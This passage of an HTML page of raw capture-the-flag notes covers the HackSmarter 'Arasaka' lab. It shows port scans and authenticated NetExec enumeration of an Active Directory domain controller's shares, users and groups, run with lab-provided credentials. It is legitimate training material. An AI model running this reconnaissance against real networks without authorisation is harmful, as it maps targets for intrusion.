@@ -1,0 +1,1992 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Arasaka Raw Notes — Manthan Bhatt</title>
+<meta name="description" content="Unedited engagement notes from the HackSmarter Arasaka lab.">
+<link rel="icon" href="/favicon.svg">
+<script>try{var t=localStorage.getItem('theme');if(t==='dark'||(!t&&matchMedia('(prefers-color-scheme: dark)').matches))document.documentElement.classList.add('dark')}catch(e){}</script>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Serif:wght@600&family=IBM+Plex+Sans:wght@400;600&family=IBM+Plex+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+:root{--paper:#F5F4F0;--paper-dim:#ECEAE3;--ink:#14151A;--ink-soft:#4A4A47;--line:#C9C7BE;--stamp:#9C2B2B;--accent-muted:#6B6455}
+:root.dark{--paper:#1A1A18;--paper-dim:#232320;--ink:#EDEBE4;--ink-soft:#A8A69C;--line:#3A3935;--stamp:#D4645F;--accent-muted:#8C8778}
+*{box-sizing:border-box}body{margin:0;background:var(--paper);color:var(--ink);font-family:'IBM Plex Sans',sans-serif;line-height:1.6}
+.wrap{max-width:920px;margin:0 auto;padding:0 24px 64px}
+.top{display:flex;justify-content:space-between;padding:20px 0;border-bottom:1px solid var(--line);font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.08em;text-transform:uppercase}
+.top a{color:var(--ink-soft);text-decoration:none}.top a:hover{color:var(--ink)}
+.banner{border-left:2px solid var(--stamp);background:var(--paper-dim);padding:14px 18px;margin:28px 0;font-size:14.5px;color:var(--ink-soft)}
+.banner b{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--stamp);display:block;margin-bottom:4px;font-weight:500}
+#out h1,#out h2{font-family:'IBM Plex Serif',serif;font-weight:600;border-top:1px solid var(--line);padding-top:22px;margin-top:36px}
+#out h3,#out h4{font-family:'IBM Plex Mono',monospace;font-size:14px;letter-spacing:.04em;margin-top:26px}
+#out p,#out li{color:var(--ink-soft);font-size:15px}
+#out code{font-family:'IBM Plex Mono',monospace;font-size:12.5px;background:var(--paper-dim);padding:1px 4px}
+#out pre{background:var(--paper-dim);border:1px solid var(--line);padding:12px 14px;overflow-x:auto;font-size:12px;line-height:1.5}
+#out pre code{background:none;padding:0}
+#out img{max-width:100%;border:1px solid var(--line);display:block;margin:14px 0}
+#out table{border-collapse:collapse;font-size:13.5px}#out td,#out th{border:1px solid var(--line);padding:6px 8px}
+</style></head><body><div class="wrap">
+<nav class="top"><a href="./">← Arasaka case file</a><a href="/#writeups">Case files</a></nav>
+<div class="banner"><b>Raw notes</b>These are my unedited notes, written live during the engagement. Cracked passwords, hashes, keys and flags are redacted; the lab-provided credentials and the passwords I set myself are left in. The case file was written with the help of AI from these notes.</div>
+<div id="out"></div></div>
+<script type="text/markdown" id="md"># Target
+- Box / room: [Arasaka](https://www.hacksmarter.org/courses/f618f837-3060-40a3-81cf-31beeaadf37a)
+- IP: 10.1.30.201
+- Creds: `faraday:hacksmarter123`
+- Difficulty: Easy
+
+# Initial Setup & Info
+```bash
+[manthan@manthanbhatt ~]$ export target=10.1.30.201
+[manthan@manthanbhatt ~]$ echo $target
+10.1.30.201
+[manthan@manthanbhatt ~]$ 
+```
+
+### Creds
+```bash
+ faraday:hacksmarter123
+```
+
+# Recon
+## Rustscan
+```bash
+[manthan@manthanbhatt ~]$ rustscan --ulimit 5000 -a $target -- -A -Pn -sV
+.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.
+| {}  }| { } |{ {__ {_   _}{ {__  /  ___} / {} \ |  `| |
+| .-. \| {_} |.-._} } | |  .-._} }\     }/  /\  \| |\  |
+`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'
+The Modern Day Port Scanner.
+________________________________________
+: http://discord.skerritt.blog         :
+: https://github.com/RustScan/RustScan :
+ --------------------------------------
+RustScan: allowing you to send UDP packets into the void 1200x faster than NMAP
+
+[~] The config file is expected to be at "/home/manthan/.rustscan.toml"
+[~] Automatically increasing ulimit value to 5000.
+Open 10.1.30.201:53
+Open 10.1.30.201:88
+Open 10.1.30.201:139
+Open 10.1.30.201:135
+Open 10.1.30.201:389
+Open 10.1.30.201:445
+Open 10.1.30.201:464
+Open 10.1.30.201:593
+Open 10.1.30.201:636
+Open 10.1.30.201:49664
+Open 10.1.30.201:49668
+Open 10.1.30.201:51056
+Open 10.1.30.201:51055
+Open 10.1.30.201:51068
+Open 10.1.30.201:51084
+Open 10.1.30.201:51105
+[~] Starting Script(s)
+```
+
+### Nmap
+```bash
+[~] Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-02 14:39 +0530
+NSE: Loaded 159 scripts for scanning.
+NSE: Script Pre-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 14:39
+Completed NSE at 14:39, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 14:39
+Completed NSE at 14:39, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 14:39
+Completed NSE at 14:39, 0.00s elapsed
+mass_dns: Using DNS server 10.97.83.57
+mass_dns: Using DNS server 2409:40c1:4a:d0d3::a9
+Initiating Parallel DNS resolution of 1 host. at 14:39
+mass_dns: 1/1 [#: 2, OK: 0, NX: 1, DR: 0, SF: 0, TR: 2, SY: 0]
+Completed Parallel DNS resolution of 1 host. at 14:39, 1.50s elapsed
+Initiating Connect Scan at 14:39
+Scanning 10.1.30.201 [16 ports]
+Discovered open port 53/tcp on 10.1.30.201
+Discovered open port 135/tcp on 10.1.30.201
+Discovered open port 445/tcp on 10.1.30.201
+Discovered open port 139/tcp on 10.1.30.201
+Discovered open port 88/tcp on 10.1.30.201
+Discovered open port 49664/tcp on 10.1.30.201
+Discovered open port 389/tcp on 10.1.30.201
+Discovered open port 51105/tcp on 10.1.30.201
+Discovered open port 49668/tcp on 10.1.30.201
+Discovered open port 51055/tcp on 10.1.30.201
+Discovered open port 51084/tcp on 10.1.30.201
+Discovered open port 464/tcp on 10.1.30.201
+Discovered open port 51068/tcp on 10.1.30.201
+Discovered open port 636/tcp on 10.1.30.201
+Discovered open port 593/tcp on 10.1.30.201
+Discovered open port 51056/tcp on 10.1.30.201
+Completed Connect Scan at 14:39, 0.65s elapsed (16 total ports)
+Initiating Service scan at 14:39
+Scanning 16 services on 10.1.30.201
+Completed Service scan at 14:40, 58.74s elapsed (16 services on 1 host)
+NSE: Script scanning 10.1.30.201.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 14:40
+Completed NSE at 14:40, 20.09s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 14:40
+Completed NSE at 14:40, 3.91s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 14:40
+Completed NSE at 14:40, 0.00s elapsed
+Nmap scan report for 10.1.30.201
+Host is up, received user-set (0.32s latency).
+Scanned at 2026-12-02 14:39:15 IST for 84s
+
+PORT      STATE SERVICE       REASON  VERSION
+53/tcp    open  domain        syn-ack Simple DNS Plus
+88/tcp    open  kerberos-sec  syn-ack Microsoft Windows Kerberos (server time: 2026-12-02 09:10:04Z)
+135/tcp   open  msrpc         syn-ack Microsoft Windows RPC
+139/tcp   open  netbios-ssn   syn-ack Microsoft Windows netbios-ssn
+389/tcp   open  ldap          syn-ack Microsoft Windows Active Directory LDAP (Domain: hacksmarter.local, Site: Default-First-Site-Name)
+| ssl-cert: Subject: commonName=DC01.hacksmarter.local
+| Subject Alternative Name: othername: 1.3.6.1.4.1.311.25.1:<unsupported>, DNS:DC01.hacksmarter.local
+| Issuer: commonName=hacksmarter-DC01-CA/domainComponent=hacksmarter
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-12-02T08:56:12
+| Not valid after:  2027-12-02T08:56:12
+| MD5:     6d3d 62cd 0195 bc15 44b9 294d dd50 8c62
+| SHA-1:   19a6 672d f489 5737 3054 8bb6 5654 2edd e61d ebf6
+| SHA-256: 6868 784b 148b 6c4d 575c 1555 fab1 d892 2372 d0ae d862 f422 29cd 3966 4b28 1f0e
+| -----BEGIN CERTIFICATE-----
+| MIIGWjCCBUKgAwIBAgITaQAAAANxGUy98qkrMAAAAAAAAzANBgkqhkiG9w0BAQsF
+| ADBSMRUwEwYKCZImiZPyLGQBGRYFbG9jYWwxGzAZBgoJkiaJk/IsZAEZFgtoYWNr
+| c21hcnRlcjEcMBoGA1UEAxMTaGFja3NtYXJ0ZXItREMwMS1DQTAeFw0yNjEyMDIw
+| ODU2MTJaFw0yNzEyMDIwODU2MTJaMCExHzAdBgNVBAMTFkRDMDEuaGFja3NtYXJ0
+| ZXIubG9jYWwwggEiMA0GCSqGSIb3DQEBAQUAA4IBDwAwggEKAoIBAQDzYfXR16Kq
+| FXSdjnoxzOynd4+MrHgbZC6Lz/oZXfXRbIgBieFjLe+5mNxCxPmm927QYMO2BiLf
+| XdTES1YoxRvHR8dCtfgQ6aysdrniyI0vKFTmURwSUaE3kEOpkcS+AEAsb10VdQQM
+| QblfUAViH7d4lnsUAqbsMSykodtA2jC67pXlA2fXi1x0ltjuS3ChfJO6tCGCRc9E
+| jypP4jwczJ8B/A/27/D8xTHxnwn6znnebSpp/UVWMFSPJ+3Zvr4m8A3vj+Rvs0FD
+| QplSTGFoVyEKiXUKuGFHL6F8Ks0lcoNGP/D6yKolsYN4+TBf7qETFr0haCF0zr/f
+| orbtD6fM3kcxAgMBAAGjggNYMIIDVDAvBgkrBgEEAYI3FAIEIh4gAEQAbwBtAGEA
+| aQBuAEMAbwBuAHQAcgBvAGwAbABlAHIwHQYDVR0lBBYwFAYIKwYBBQUHAwIGCCsG
+| AQUFBwMBMA4GA1UdDwEB/wQEAwIFoDB4BgkqhkiG9w0BCQ8EazBpMA4GCCqGSIb3
+| DQMCAgIAgDAOBggqhkiG9w0DBAICAIAwCwYJYIZIAWUDBAEqMAsGCWCGSAFlAwQB
+| LTALBglghkgBZQMEAQIwCwYJYIZIAWUDBAEFMAcGBSsOAwIHMAoGCCqGSIb3DQMH
+| MB0GA1UdDgQWBBTJLq+SNJO7W8oryTKa840nO7LsOjAfBgNVHSMEGDAWgBRyXthk
+| ONN3zJPSEEp+rHeXhgFBMTCB1AYDVR0fBIHMMIHJMIHGoIHDoIHAhoG9bGRhcDov
+| Ly9DTj1oYWNrc21hcnRlci1EQzAxLUNBLENOPURDMDEsQ049Q0RQLENOPVB1Ymxp
+| YyUyMEtleSUyMFNlcnZpY2VzLENOPVNlcnZpY2VzLENOPUNvbmZpZ3VyYXRpb24s
+| REM9aGFja3NtYXJ0ZXIsREM9bG9jYWw/Y2VydGlmaWNhdGVSZXZvY2F0aW9uTGlz
+| dD9iYXNlP29iamVjdENsYXNzPWNSTERpc3RyaWJ1dGlvblBvaW50MIHLBggrBgEF
+| BQcBAQSBvjCBuzCBuAYIKwYBBQUHMAKGgatsZGFwOi8vL0NOPWhhY2tzbWFydGVy
+| LURDMDEtQ0EsQ049QUlBLENOPVB1YmxpYyUyMEtleSUyMFNlcnZpY2VzLENOPVNl
+| cnZpY2VzLENOPUNvbmZpZ3VyYXRpb24sREM9aGFja3NtYXJ0ZXIsREM9bG9jYWw/
+| Y0FDZXJ0aWZpY2F0ZT9iYXNlP29iamVjdENsYXNzPWNlcnRpZmljYXRpb25BdXRo
+| b3JpdHkwQgYDVR0RBDswOaAfBgkrBgEEAYI3GQGgEgQQPs7PEBOOh0WTDf6YzjqV
+| BYIWREMwMS5oYWNrc21hcnRlci5sb2NhbDBPBgkrBgEEAYI3GQIEQjBAoD4GCisG
+| AQQBgjcZAgGgMAQuUy0xLTUtMjEtMzE1NDQxMzQ3MC0zMzQwNzM3MDI2LTI3NDg3
+| MjU3OTktMTAwMDANBgkqhkiG9w0BAQsFAAOCAQEApjTR7CAyb6H8X9E4anIbNgyh
+| W3Yaa/P3Vivya9SA9JcwhS3ZCtblKGvwzETj6HJO4GUqRbKZ1gPqwfTXXwVVD9OD
+| Ms08UWLB1MLyrBF4W2CHOZfJS/5Vgr2pSAI4xjb1P7dghkquVbvhDXtN1q/qKGAO
+| j/3JpyxRz5bjDDpBlQ6MSwMqHmECVyxbvPBFW61Fv8Y0suW0mJjNi2oGZpS8A28U
+| Kbas375YRxvNggDLuhsepNUZwW+JpVL8JWgxGj/X2jVhkRMbDb9pqC9aTN4TVcfH
+| s29tCVs+WGxeiJ4assGTHchBci+HSC+gdSw3kLopED3ylltauFScDNwBGdqS2A==
+|_-----END CERTIFICATE-----
+|_ssl-date: TLS randomness does not represent time
+445/tcp   open  microsoft-ds? syn-ack
+464/tcp   open  kpasswd5?     syn-ack
+593/tcp   open  ncacn_http    syn-ack Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  ssl/ldap      syn-ack Microsoft Windows Active Directory LDAP (Domain: hacksmarter.local, Site: Default-First-Site-Name)
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: commonName=DC01.hacksmarter.local
+| Subject Alternative Name: othername: 1.3.6.1.4.1.311.25.1:<unsupported>, DNS:DC01.hacksmarter.local
+| Issuer: commonName=hacksmarter-DC01-CA/domainComponent=hacksmarter
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-12-02T08:56:12
+| Not valid after:  2027-12-02T08:56:12
+| MD5:     6d3d 62cd 0195 bc15 44b9 294d dd50 8c62
+| SHA-1:   19a6 672d f489 5737 3054 8bb6 5654 2edd e61d ebf6
+| SHA-256: 6868 784b 148b 6c4d 575c 1555 fab1 d892 2372 d0ae d862 f422 29cd 3966 4b28 1f0e
+| -----BEGIN CERTIFICATE-----
+| MIIGWjCCBUKgAwIBAgITaQAAAANxGUy98qkrMAAAAAAAAzANBgkqhkiG9w0BAQsF
+| ADBSMRUwEwYKCZImiZPyLGQBGRYFbG9jYWwxGzAZBgoJkiaJk/IsZAEZFgtoYWNr
+| c21hcnRlcjEcMBoGA1UEAxMTaGFja3NtYXJ0ZXItREMwMS1DQTAeFw0yNjEyMDIw
+| ODU2MTJaFw0yNzEyMDIwODU2MTJaMCExHzAdBgNVBAMTFkRDMDEuaGFja3NtYXJ0
+| ZXIubG9jYWwwggEiMA0GCSqGSIb3DQEBAQUAA4IBDwAwggEKAoIBAQDzYfXR16Kq
+| FXSdjnoxzOynd4+MrHgbZC6Lz/oZXfXRbIgBieFjLe+5mNxCxPmm927QYMO2BiLf
+| XdTES1YoxRvHR8dCtfgQ6aysdrniyI0vKFTmURwSUaE3kEOpkcS+AEAsb10VdQQM
+| QblfUAViH7d4lnsUAqbsMSykodtA2jC67pXlA2fXi1x0ltjuS3ChfJO6tCGCRc9E
+| jypP4jwczJ8B/A/27/D8xTHxnwn6znnebSpp/UVWMFSPJ+3Zvr4m8A3vj+Rvs0FD
+| QplSTGFoVyEKiXUKuGFHL6F8Ks0lcoNGP/D6yKolsYN4+TBf7qETFr0haCF0zr/f
+| orbtD6fM3kcxAgMBAAGjggNYMIIDVDAvBgkrBgEEAYI3FAIEIh4gAEQAbwBtAGEA
+| aQBuAEMAbwBuAHQAcgBvAGwAbABlAHIwHQYDVR0lBBYwFAYIKwYBBQUHAwIGCCsG
+| AQUFBwMBMA4GA1UdDwEB/wQEAwIFoDB4BgkqhkiG9w0BCQ8EazBpMA4GCCqGSIb3
+| DQMCAgIAgDAOBggqhkiG9w0DBAICAIAwCwYJYIZIAWUDBAEqMAsGCWCGSAFlAwQB
+| LTALBglghkgBZQMEAQIwCwYJYIZIAWUDBAEFMAcGBSsOAwIHMAoGCCqGSIb3DQMH
+| MB0GA1UdDgQWBBTJLq+SNJO7W8oryTKa840nO7LsOjAfBgNVHSMEGDAWgBRyXthk
+| ONN3zJPSEEp+rHeXhgFBMTCB1AYDVR0fBIHMMIHJMIHGoIHDoIHAhoG9bGRhcDov
+| Ly9DTj1oYWNrc21hcnRlci1EQzAxLUNBLENOPURDMDEsQ049Q0RQLENOPVB1Ymxp
+| YyUyMEtleSUyMFNlcnZpY2VzLENOPVNlcnZpY2VzLENOPUNvbmZpZ3VyYXRpb24s
+| REM9aGFja3NtYXJ0ZXIsREM9bG9jYWw/Y2VydGlmaWNhdGVSZXZvY2F0aW9uTGlz
+| dD9iYXNlP29iamVjdENsYXNzPWNSTERpc3RyaWJ1dGlvblBvaW50MIHLBggrBgEF
+| BQcBAQSBvjCBuzCBuAYIKwYBBQUHMAKGgatsZGFwOi8vL0NOPWhhY2tzbWFydGVy
+| LURDMDEtQ0EsQ049QUlBLENOPVB1YmxpYyUyMEtleSUyMFNlcnZpY2VzLENOPVNl
+| cnZpY2VzLENOPUNvbmZpZ3VyYXRpb24sREM9aGFja3NtYXJ0ZXIsREM9bG9jYWw/
+| Y0FDZXJ0aWZpY2F0ZT9iYXNlP29iamVjdENsYXNzPWNlcnRpZmljYXRpb25BdXRo
+| b3JpdHkwQgYDVR0RBDswOaAfBgkrBgEEAYI3GQGgEgQQPs7PEBOOh0WTDf6YzjqV
+| BYIWREMwMS5oYWNrc21hcnRlci5sb2NhbDBPBgkrBgEEAYI3GQIEQjBAoD4GCisG
+| AQQBgjcZAgGgMAQuUy0xLTUtMjEtMzE1NDQxMzQ3MC0zMzQwNzM3MDI2LTI3NDg3
+| MjU3OTktMTAwMDANBgkqhkiG9w0BAQsFAAOCAQEApjTR7CAyb6H8X9E4anIbNgyh
+| W3Yaa/P3Vivya9SA9JcwhS3ZCtblKGvwzETj6HJO4GUqRbKZ1gPqwfTXXwVVD9OD
+| Ms08UWLB1MLyrBF4W2CHOZfJS/5Vgr2pSAI4xjb1P7dghkquVbvhDXtN1q/qKGAO
+| j/3JpyxRz5bjDDpBlQ6MSwMqHmECVyxbvPBFW61Fv8Y0suW0mJjNi2oGZpS8A28U
+| Kbas375YRxvNggDLuhsepNUZwW+JpVL8JWgxGj/X2jVhkRMbDb9pqC9aTN4TVcfH
+| s29tCVs+WGxeiJ4assGTHchBci+HSC+gdSw3kLopED3ylltauFScDNwBGdqS2A==
+|_-----END CERTIFICATE-----
+
+49664/tcp open  msrpc         syn-ack Microsoft Windows RPC
+49668/tcp open  msrpc         syn-ack Microsoft Windows RPC
+51055/tcp open  ncacn_http    syn-ack Microsoft Windows RPC over HTTP 1.0
+51056/tcp open  msrpc         syn-ack Microsoft Windows RPC
+51068/tcp open  msrpc         syn-ack Microsoft Windows RPC
+51084/tcp open  msrpc         syn-ack Microsoft Windows RPC
+51105/tcp open  msrpc         syn-ack Microsoft Windows RPC
+Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled and required
+|_clock-skew: 39s
+| smb2-time: 
+|   date: 2026-12-02T09:10:58
+|_  start_date: N/A
+| p2p-conficker: 
+|   Checking for Conficker.C or higher...
+|   Check 1 (port 19283/tcp): CLEAN (Couldn't establish connection (TIMEOUT))
+|   Check 2 (port 34947/tcp): CLEAN (Couldn't establish connection (TIMEOUT))
+|   Check 3 (port 45823/udp): CLEAN (Couldn't receive bytes: TIMEOUT)
+|   Check 4 (port 43379/udp): CLEAN (Couldn't receive bytes: TIMEOUT)
+|_  0/4 checks are positive: Host is CLEAN or ports are blocked
+
+NSE: Script Post-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 14:40
+Completed NSE at 14:40, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 14:40
+Completed NSE at 14:40, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 14:40
+Completed NSE at 14:40, 0.00s elapsed
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 85.06 seconds
+
+[manthan@manthanbhatt ~]$ 
+```
+
+# Enum using creds for `faraday`
+###  faraday:hacksmarter123
+
+- Checking shares the user is part of
+```bash
+[manthan@manthanbhatt ~]$ nxc smb $target -u 'faraday' -p 'hacksmarter123' --shares
+SMB         10.1.30.201     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hacksmarter.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.1.30.201     445    DC01             [+] hacksmarter.local\faraday:hacksmarter123 
+SMB         10.1.30.201     445    DC01             [*] Enumerated shares
+SMB         10.1.30.201     445    DC01             Share           Permissions            Remark
+SMB         10.1.30.201     445    DC01             -----           -----------            ------
+SMB         10.1.30.201     445    DC01             ADMIN$                                 Remote Admin
+SMB         10.1.30.201     445    DC01             C$                                     Default share
+SMB         10.1.30.201     445    DC01             IPC$            READ                   Remote IPC
+SMB         10.1.30.201     445    DC01             NETLOGON        READ                   Logon server share 
+SMB         10.1.30.201     445    DC01             SYSVOL          READ                   Logon server share 
+[manthan@manthanbhatt ~]$ 
+```
+>[!Note] Nothing unique
+
+- Checking ntlm hashes
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc smb $target -u 'faraday' -p 'hacksmarter123' -M ntlmv1
+SMB         10.1.30.201     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hacksmarter.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.1.30.201     445    DC01             [+] hacksmarter.local\faraday:hacksmarter123 
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+- Enumerating users
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc ldap $target -u 'faraday' -p 'hacksmarter123' --users-export output.txt
+LDAP        10.1.30.201     389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) (signing:None) (channel binding:Never) 
+LDAP        10.1.30.201     389    DC01             [+] hacksmarter.local\faraday:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             [*] Enumerated 15 domain users: hacksmarter.local
+LDAP        10.1.30.201     389    DC01             -Username-                    -Last PW Set-       -BadPW-  -Description-                                               
+LDAP        10.1.30.201     389    DC01             Administrator                 2025-09-19 04:10:20 0        Built-in account for administering the computer/domain      
+LDAP        10.1.30.201     389    DC01             Guest                         <never>             0        Built-in account for guest access to the computer/domain    
+LDAP        10.1.30.201     389    DC01             krbtgt                        2025-09-21 08:21:44 0        Key Distribution Center Service Account                     
+LDAP        10.1.30.201     389    DC01             Goro                          2025-09-21 20:30:31 0        Loyal to a fault                                            
+LDAP        10.1.30.201     389    DC01             alt.svc                       2025-09-21 20:37:42 0        Trapped for eternity                                        
+LDAP        10.1.30.201     389    DC01             Yorinobu                      2025-09-21 20:42:44 0                                                                    
+LDAP        10.1.30.201     389    DC01             Hanako                        2025-09-21 20:29:03 0        Waiting at embers                                           
+LDAP        10.1.30.201     389    DC01             Faraday                       2025-09-21 20:36:45 0                                                                    
+LDAP        10.1.30.201     389    DC01             Smasher                       2025-09-21 20:31:20 0                                                                    
+LDAP        10.1.30.201     389    DC01             Soulkiller.svc                2025-09-21 21:00:13 0        Certificate managment for soulkiller AI                     
+LDAP        10.1.30.201     389    DC01             Hellman                       2025-09-21 20:34:19 0                                                                    
+LDAP        10.1.30.201     389    DC01             kei.svc                       2025-09-21 20:35:16 0        Trapped for eternity                                        
+LDAP        10.1.30.201     389    DC01             Silverhand.svc                2025-09-21 20:33:10 0        Trapped for eternity                                        
+LDAP        10.1.30.201     389    DC01             Oda                           2025-09-21 20:32:14 0                                                                    
+LDAP        10.1.30.201     389    DC01             the_emperor                   2025-11-06 22:49:03 0                                                                    
+LDAP        10.1.30.201     389    DC01             [*] Writing 15 local users to output.txt
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+##### List of all Users
+```bash
+Administrator
+Guest
+krbtgt
+Goro
+alt.svc
+Yorinobu
+Hanako
+Faraday
+Smasher
+Soulkiller.svc
+Hellman
+kei.svc
+Silverhand.svc
+Oda
+the_emperor
+```
+
+
+- Enumerating Groups
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc ldap $target -u 'faraday' -p 'hacksmarter123' --groups
+LDAP        10.1.30.201     389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) (signing:None) (channel binding:Never) 
+LDAP        10.1.30.201     389    DC01             [+] hacksmarter.local\faraday:hacksmarter123 
+LDAP        10.1.30.201     389    DC01             -Group-                                  -Members- -Description-                                               
+LDAP        10.1.30.201     389    DC01             Administrators                           3         Administrators have complete and unrestricted access to the computer/domain
+LDAP        10.1.30.201     389    DC01             Users                                    3         Users are prevented from making accidental or intentional system-wide changes and can run most applications
+LDAP        10.1.30.201     389    DC01             Guests                                   2         Guests have the same access as members of the Users group by default, except for the Guest account which is further restricted
+LDAP        10.1.30.201     389    DC01             Print Operators                          0         Members can administer printers installed on domain controllers
+LDAP        10.1.30.201     389    DC01             Backup Operators                         0         Backup Operators can override security restrictions for the sole purpose of backing up or restoring files
+LDAP        10.1.30.201     389    DC01             Replicator                               0         Supports file replication in a domain
+LDAP        10.1.30.201     389    DC01             Remote Desktop Users                     1         Members in this group are granted the right to logon remotely
+LDAP        10.1.30.201     389    DC01             Network Configuration Operators          0         Members in this group can have some administrative privileges to manage configuration of networking features
+LDAP        10.1.30.201     389    DC01             Performance Monitor Users                0         Members of this group can access performance counter data locally and remotely
+LDAP        10.1.30.201     389    DC01             Performance Log Users                    0         Members of this group may schedule logging of performance counters, enable trace providers, and collect event traces both locally and via remote access to this computer
+LDAP        10.1.30.201     389    DC01             Distributed COM Users                    0         Members are allowed to launch, activate and use Distributed COM objects on this machine.
+LDAP        10.1.30.201     389    DC01             IIS_IUSRS                                1         Built-in group used by Internet Information Services.
+LDAP        10.1.30.201     389    DC01             Cryptographic Operators                  0         Members are authorized to perform cryptographic operations.
+LDAP        10.1.30.201     389    DC01             Event Log Readers                        0         Members of this group can read event logs from local machine
+LDAP        10.1.30.201     389    DC01             Certificate Service DCOM Access          1         Members of this group are allowed to connect to Certification Authorities in the enterprise
+LDAP        10.1.30.201     389    DC01             RDS Remote Access Servers                0         Servers in this group enable users of RemoteApp programs and personal virtual desktops access to these resources. In Internet-facing deployments, these servers are typically deployed in an edge network. This group needs to be populated on servers running RD Connection Broker. RD Gateway servers and RD Web Access servers used in the deployment need to be in this group.
+LDAP        10.1.30.201     389    DC01             RDS Endpoint Servers                     0         Servers in this group run virtual machines and host sessions where users RemoteApp programs and personal virtual desktops run. This group needs to be populated on servers running RD Connection Broker. RD Session Host servers and RD Virtualization Host servers used in the deployment need to be in this group.
+LDAP        10.1.30.201     389    DC01             RDS Management Servers                   0         Servers in this group can perform routine administrative actions on servers running Remote Desktop Services. This group needs to be populated on all servers in a Remote Desktop Services deployment. The servers running the RDS Central Management service must be included in this group.
+LDAP        10.1.30.201     389    DC01             Hyper-V Administrators                   0         Members of this group have complete and unrestricted access to all features of Hyper-V.
+LDAP        10.1.30.201     389    DC01             Access Control Assistance Operators      0         Members of this group can remotely query authorization attributes and permissions for resources on this computer.
+LDAP        10.1.30.201     389    DC01             Remote Management Users                  1         Members of this group can access WMI resources over management protocols (such as WS-Management via the Windows Remote Management service). This applies only to WMI namespaces that grant access to the user.
+LDAP        10.1.30.201     389    DC01             Storage Replica Administrators           0         Members of this group have complete and unrestricted access to all features of Storage Replica.
+LDAP        10.1.30.201     389    DC01             Domain Computers                         0         All workstations and servers joined to the domain
+LDAP        10.1.30.201     389    DC01             Domain Controllers                       0         All domain controllers in the domain
+LDAP        10.1.30.201     389    DC01             Schema Admins                            1         Designated administrators of the schema
+LDAP        10.1.30.201     389    DC01             Enterprise Admins                        1         Designated administrators of the enterprise
+LDAP        10.1.30.201     389    DC01             Cert Publishers                          1         Members of this group are permitted to publish certificates to the directory
+LDAP        10.1.30.201     389    DC01             Domain Admins                            2         Designated administrators of the domain
+LDAP        10.1.30.201     389    DC01             Domain Users                             0         All domain users
+LDAP        10.1.30.201     389    DC01             Domain Guests                            0         All domain guests
+LDAP        10.1.30.201     389    DC01             Group Policy Creator Owners              1         Members in this group can modify group policy for the domain
+LDAP        10.1.30.201     389    DC01             RAS and IAS Servers                      0         Servers in this group can access remote access properties of users
+LDAP        10.1.30.201     389    DC01             Server Operators                         0         Members can administer domain servers
+LDAP        10.1.30.201     389    DC01             Account Operators                        0         Members can administer domain user and group accounts
+LDAP        10.1.30.201     389    DC01             Pre-Windows 2000 Compatible Access       2         A backward compatibility group which allows read access on all users and groups in the domain
+LDAP        10.1.30.201     389    DC01             Incoming Forest Trust Builders           0         Members of this group can create incoming, one-way trusts to this forest
+LDAP        10.1.30.201     389    DC01             Windows Authorization Access Group       1         Members of this group have access to the computed tokenGroupsGlobalAndUniversal attribute on User objects
+LDAP        10.1.30.201     389    DC01             Terminal Server License Servers          0         Members of this group can update user accounts in Active Directory with information about license issuance, for the purpose of tracking and reporting TS Per User CAL usage
+LDAP        10.1.30.201     389    DC01             Allowed RODC Password Replication Group  0         Members in this group can have their passwords replicated to all read-only domain controllers in the domain
+LDAP        10.1.30.201     389    DC01             Denied RODC Password Replication Group   8         Members in this group cannot have their passwords replicated to any read-only domain controllers in the domain
+LDAP        10.1.30.201     389    DC01             Read-only Domain Controllers             0         Members of this group are Read-Only Domain Controllers in the domain
+LDAP        10.1.30.201     389    DC01             Enterprise Read-only Domain Controllers  0         Members of this group are Read-Only Domain Controllers in the enterprise
+LDAP        10.1.30.201     389    DC01             Cloneable Domain Controllers             0         Members of this group that are domain controllers may be cloned.
+LDAP        10.1.30.201     389    DC01             Protected Users                          0         Members of this group are afforded additional protections against authentication security threats. See http://go.microsoft.com/fwlink/?LinkId=298939 for more information.
